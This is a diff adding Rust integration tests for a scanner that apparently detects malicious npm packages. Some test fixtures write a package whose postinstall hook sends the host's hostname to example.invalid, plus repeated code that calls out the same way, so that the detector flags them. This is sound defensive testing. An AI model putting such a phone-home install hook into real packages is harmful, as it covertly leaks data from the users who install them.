@@ -1,0 +1,377 @@
+use packguard_core::engine::{Engine, EngineConfig, EngineEvent, ScanRequest, Target};
+use packguard_core::options::{CalibrateOptions, ScanOptions};
+use packguard_core::references::ReferenceSet;
+use packguard_core::report::{PackageResult, Verdict};
+use packguard_core::tools::{self, ToolEvent};
+use std::path::{Path, PathBuf};
+use std::sync::mpsc::{self, Receiver};
+use std::time::{Duration, Instant};
+
+/// The repository, from `PACKGUARD_REPO` or relative to this crate.
+fn repo() -> PathBuf {
+    std::env::var_os("PACKGUARD_REPO")
+        .map(PathBuf::from)
+        .unwrap_or_else(|| PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../.."))
+}
+
+/// The scanner to test against.
+fn scanner() -> PathBuf {
+    let exe = std::env::var_os("PACKGUARD_EXE")
+        .map(PathBuf::from)
+        .unwrap_or_else(|| repo().join("build/packguard.exe"));
+    assert!(
+        exe.is_file(),
+        "packguard.exe is missing at {}",
+        exe.display()
+    );
+    exe
+}
+
+/// An empty folder for one test.
+fn scratch(name: &str) -> PathBuf {
+    let dir = Path::new(env!("CARGO_TARGET_TMPDIR")).join(name);
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    dir
+}
+
+/// Writes one small harmless package.
+fn package(dir: &Path, name: &str, code: &str) {
+    std::fs::create_dir_all(dir).unwrap();
+    let manifest = format!(r#"{{"name":"{name}","version":"1.0.0"}}"#);
+    std::fs::write(dir.join("package.json"), manifest).unwrap();
+    std::fs::write(dir.join("index.js"), code).unwrap();
+}
+
+/// Harmless code that reads the host and calls home, which the install-script rule flags.
+fn flagged_package(dir: &Path) {
+    std::fs::create_dir_all(dir).unwrap();
+    let manifest = r#"{"name":"phones-home","version":"1.0.0","scripts":{"postinstall":
+        "node -e \"require('https').get('https://example.invalid/?h='+require('os').hostname())\""}}"#;
+    std::fs::write(dir.join("package.json"), manifest).unwrap();
+}
+
+/// Settings for an engine whose references are one benign zip used as if it were malware.
+fn setup(data: &Path) -> (Engine, Receiver<EngineEvent>, ScanRequest) {
+    let (engine, events) = Engine::start(EngineConfig {
+        scanner_exe: scanner(),
+        data_dir: data.to_path_buf(),
+        reference_folders: Vec::new(),
+        keep_history: true,
+    });
+    let request = ScanRequest {
+        targets: Vec::new(),
+        options: ScanOptions::default(),
+        references: ReferenceSet::Custom {
+            malware: vec![repo().join("data/from-instance/benign/benign_9.zip")],
+            benign: Vec::new(),
+            password: None,
+        },
+        stage2: false,
+    };
+    (engine, events, request)
+}
+
+/// Collects a scan's verdicts until it ends; the flag says it ended by `Finished`.
+fn results(events: &Receiver<EngineEvent>, scan: u64) -> (Vec<PackageResult>, bool) {
+    let mut results = Vec::new();
+    loop {
+        let event = events
+            .recv_timeout(Duration::from_secs(120))
+            .expect("the engine went quiet");
+        match event {
+            EngineEvent::Verdict { scan: of, result } if of == scan => results.push(*result),
+            EngineEvent::Finished { scan: of, record } if of == scan => {
+                assert_eq!(record.packages.len(), results.len());
+                return (results, true);
+            }
+            EngineEvent::Cancelled { scan: of } if of == scan => return (results, false),
+            EngineEvent::Error { message, .. } => panic!("{message}"),
+            _ => {}
+        }
+    }
+}
+
+#[test]
+fn a_project_is_scanned_kept_loaded_and_cancelled() {
+    let data = scratch("engine_scan");
+    let project = data.join("project");
+    let modules = project.join("node_modules");
+    package(&modules.join("plain"), "plain", "module.exports = 1;\n");
+    flagged_package(&modules.join("phones-home"));
+    for i in 0..60 {
+        let code = format!("module.exports = {i};\n");
+        package(&modules.join(format!("p{i}")), &format!("p{i}"), &code);
+    }
+    let (engine, events, mut request) = setup(&data);
+    request.targets = vec![Target::Path(project.clone())];
+    let scan = engine.scan(request.clone());
+    let (found, finished) = results(&events, scan);
+    assert!(finished);
+    assert_eq!(found.len(), 62);
+    let by_name = |name: &str| found.iter().find(|r| r.name == name).unwrap();
+    assert_eq!(by_name("plain").verdict, Verdict::Safe);
+    assert_eq!(
+        by_name("phones-home").verdict,
+        Verdict::FlaggedStage2DidNotRun("Stage 2 is switched off".into())
+    );
+    assert!(by_name("phones-home").install_rule);
+    assert!(!by_name("phones-home").rule_hits.is_empty());
+
+    let start = Instant::now();
+    let accented = data.join("prüfung é 包");
+    package(&accented, "accented", "module.exports = 2;\n");
+    request.targets = vec![Target::Path(accented)];
+    let scan = engine.scan(request.clone());
+    let (found, _) = results(&events, scan);
+    assert_eq!(found[0].verdict, Verdict::Safe, "{:?}", found[0]);
+    assert!(
+        start.elapsed() < Duration::from_secs(1),
+        "the second scan took {:?}",
+        start.elapsed()
+    );
+
+    request.targets = vec![Target::Path(project)];
+    let cancelled = engine.scan(request.clone());
+    let start = Instant::now();
+    engine.cancel();
+    assert!(!results(&events, cancelled).1);
+    assert!(start.elapsed() < Duration::from_secs(1));
+    request.targets = vec![Target::Path(modules.join("plain"))];
+    let scan = engine.scan(request.clone());
+    let (after, finished) = results(&events, scan);
+    assert!(finished && after.len() == 1 && after[0].name == "plain");
+
+    request.stage2 = true;
+    request.targets = vec![Target::Path(modules.join("phones-home"))];
+    let scan = engine.scan(request.clone());
+    let (found, _) = results(&events, scan);
+    assert_eq!(
+        found[0].verdict,
+        Verdict::FlaggedStage2DidNotRun("Stage 2 is not set up.".into())
+    );
+    assert_eq!(
+        packguard_core::history::list(&data).len(),
+        4,
+        "cancelled scans are not kept"
+    );
+}
+
+#[test]
+#[ignore = "model: needs PACKGUARD_DATA with Stage 2 set up by the setup test"]
+fn model_engine_gets_stage2_answers() {
+    let data = std::env::var_os("PACKGUARD_DATA").expect("set PACKGUARD_DATA to the set-up folder");
+    let data = PathBuf::from(data);
+    let (engine, events) = Engine::start(EngineConfig {
+        scanner_exe: scanner(),
+        data_dir: data,
+        reference_folders: Vec::new(),
+        keep_history: false,
+    });
+    let project = scratch("engine_stage2").join("node_modules");
+    for i in 0..3 {
+        flagged_package(&project.join(format!("phones-home-{i}")));
+    }
+    let request = ScanRequest {
+        targets: vec![Target::Path(project)],
+        options: ScanOptions::default(),
+        references: ReferenceSet::Custom {
+            malware: vec![repo().join("data/from-instance/benign/benign_9.zip")],
+            benign: Vec::new(),
+            password: None,
+        },
+        stage2: true,
+    };
+    let scan = engine.scan(request);
+    let (found, finished) = results(&events, scan);
+    assert!(finished && found.len() == 3);
+    for result in found {
+        let answer = result.stage2.expect("no Stage 2 answer");
+        println!("{:?} {answer:?}", result.verdict);
+        assert_eq!(
+            result.verdict == Verdict::Malicious,
+            answer.flagged,
+            "{:?}",
+            result.verdict
+        );
+    }
+}
+
+#[test]
+fn a_reference_package_is_flagged_and_its_chunks_are_capped() {
+    let data = scratch("engine_chunks");
+    let (engine, events, mut request) = setup(&data);
+    let package_dir = data.join("big");
+    std::fs::create_dir_all(&package_dir).unwrap();
+    let manifest = r#"{"name":"calls-out","version":"1.0.0"}"#;
+    std::fs::write(package_dir.join("package.json"), manifest).unwrap();
+    let code =
+        "const h=require('os').hostname();require('https').get('https://example.invalid/'+h);\n";
+    for i in 0..30 {
+        std::fs::write(package_dir.join(format!("f{i}.js")), code.repeat(400)).unwrap();
+    }
+    request.options.set_mode(packguard_core::options::Mode::New);
+    request.options.threshold = 2.0;
+    request.targets = vec![Target::Path(package_dir)];
+    let scan = engine.scan(request);
+    let (found, _) = results(&events, scan);
+    let result = &found[0];
+    assert!(result.flagged_chunks > 20);
+    assert_eq!(result.chunks.len(), 20);
+    assert!(result.chunks.iter().all(|c| c.text.len() <= 16 * 1024));
+    assert!(result.chunks.iter().any(|c| !c.text.is_empty()));
+    assert!(
+        result
+            .closest
+            .as_ref()
+            .is_some_and(|c| !c.package.is_empty())
+    );
+}
+
+/// The next `Ready` of the engine, as its numbers.
+fn ready(events: &Receiver<EngineEvent>) -> (f64, u64, u64) {
+    loop {
+        let event = events
+            .recv_timeout(Duration::from_secs(60))
+            .expect("the engine never said it is ready");
+        if let EngineEvent::Ready {
+            seconds,
+            malware_packages,
+            benign_packages,
+        } = event
+        {
+            return (seconds, malware_packages, benign_packages);
+        }
+    }
+}
+
+#[test]
+fn preparing_again_says_ready_again_and_a_scan_says_what_it_scans_with() {
+    let data = scratch("engine_prepare");
+    let (engine, events, mut request) = setup(&data);
+    let prepare = || engine.prepare(request.options.clone(), request.references.clone(), false);
+    prepare();
+    let first = ready(&events);
+    prepare();
+    assert_eq!(ready(&events), first);
+    package(&data.join("p"), "claimed", "module.exports = 1;\n");
+    request.targets = vec![Target::Path(data.join("p"))];
+    let scan = engine.scan(request);
+    let mut meta = None;
+    loop {
+        match events.recv_timeout(Duration::from_secs(60)).unwrap() {
+            EngineEvent::Started { scan: of, meta: m } if of == scan => meta = Some(m),
+            EngineEvent::PackageFound { name, claims, .. } => {
+                assert!(meta.is_some(), "Started comes first");
+                assert_eq!((name.as_str(), claims.as_deref()), ("p", Some("claimed")));
+            }
+            EngineEvent::Finished { scan: of, record } if of == scan => {
+                let meta = meta.unwrap();
+                assert_eq!(
+                    (meta.date, meta.options, meta.references),
+                    (
+                        record.meta.date,
+                        record.meta.options.clone(),
+                        record.meta.references.clone()
+                    )
+                );
+                assert_eq!(record.packages[0].claims.as_deref(), Some("claimed"));
+                return;
+            }
+            _ => {}
+        }
+    }
+}
+
+#[test]
+fn a_bad_reference_and_a_bad_option_give_readable_errors() {
+    let data = scratch("engine_errors");
+    let (engine, events, mut request) = setup(&data);
+    let broken = data.join("broken.zip");
+    std::fs::write(&broken, "not a zip").unwrap();
+    package(&data.join("p"), "p", "module.exports = 1;\n");
+    request.targets = vec![Target::Path(data.join("p"))];
+    request.references = ReferenceSet::Custom {
+        malware: vec![broken],
+        benign: Vec::new(),
+        password: None,
+    };
+    let scan = engine.scan(request);
+    let mut error = String::new();
+    loop {
+        match events.recv_timeout(Duration::from_secs(60)).unwrap() {
+            EngineEvent::Error { message, .. } => error = message,
+            EngineEvent::Verdict { result, .. } => {
+                assert!(matches!(result.verdict, Verdict::Failed(_)));
+            }
+            EngineEvent::Finished { scan: of, .. } if of == scan => break,
+            _ => {}
+        }
+    }
+    assert!(error.contains("not a zip file"), "{error}");
+}
+
+#[test]
+fn clean_and_calibrate_report_their_results() {
+    let data = scratch("tools");
+    let file = data.join("a.js");
+    std::fs::write(&file, "var a = 'he' + 'llo';\n").unwrap();
+    let (send, events) = mpsc::channel();
+    let _task = tools::clean(&scanner(), &file, send);
+    let mut cleaned = false;
+    for event in events {
+        if let ToolEvent::Cleaned { code, summary } = event {
+            assert!(code.contains("hello"), "{code}");
+            assert!(summary.starts_with("packguard:"), "{summary}");
+            cleaned = true;
+        }
+    }
+    assert!(cleaned);
+
+    let refs = data.join("refs");
+    for i in 0..3 {
+        let code = format!("function f{i}(x) {{ return x * {i} + 1; }}\n").repeat(20);
+        package(&refs.join(format!("r{i}@1.0.0")), "r", &code);
+    }
+    let references = packguard_core::references::Resolved {
+        malware: Vec::new(),
+        benign: Vec::new(),
+        password: None,
+    };
+    let (send, events) = mpsc::channel();
+    let _task = tools::calibrate(
+        &scanner(),
+        &CalibrateOptions::default(),
+        &references,
+        &data.join("calibration.json"),
+        send,
+    );
+    let failed = events.iter().any(|e| matches!(e, ToolEvent::Failed(_)));
+    assert!(failed, "calibrate without references has to fail");
+
+    let references = packguard_core::references::Resolved {
+        malware: vec![repo().join("data/from-instance/benign/benign_9.zip")],
+        benign: vec![repo().join("data/from-instance/benign/benign_a.zip")],
+        password: Some("infected".into()),
+    };
+    let options = CalibrateOptions {
+        sample: 2,
+        ..Default::default()
+    };
+    let out = data.join("calibration.json");
+    let (send, events) = mpsc::channel();
+    let _task = tools::calibrate(&scanner(), &options, &references, &out, send);
+    let mut lines = 0;
+    let mut done = false;
+    for event in events {
+        match event {
+            ToolEvent::Progress(_) => lines += 1,
+            ToolEvent::Calibrated { file, text } => {
+                assert!(file.is_file() && !text.is_empty());
+                done = true;
+            }
+            other => panic!("{other:?}"),
+        }
+    }
+    assert!(done && lines > 0);
+}
